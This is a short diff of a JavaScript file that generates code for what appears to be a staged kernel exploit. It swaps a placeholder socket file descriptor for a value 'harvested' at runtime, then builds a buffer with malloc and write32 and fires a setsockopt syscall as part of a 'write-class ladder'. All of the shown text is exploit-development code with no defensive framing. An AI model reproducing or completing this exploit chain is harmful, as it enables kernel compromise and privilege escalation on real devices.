@@ -26,7 +26,7 @@ const kernOld = [
 ].join('\n');
 const o1New = [
   "  // O1: P1 write-class ladder (P1_FD = the v6c sock4 ret, patched)",
-  "  const P1_FD = 3; // PATCH ME at harvest",
+  "  const P1_FD = 16; // sock4 fd, Boot 7-REDO harvest",
   '  const ctlbuf = malloc(0x40);',
   '  write32(ctlbuf, 0x2b); // a canary option length',
   "  krecon_req(SYSCALL.setsockopt, [P1_FD, 0, 1, ctlbuf, 4], { kind: 'val', name: 'ipopt_set' }); krecon_str();",
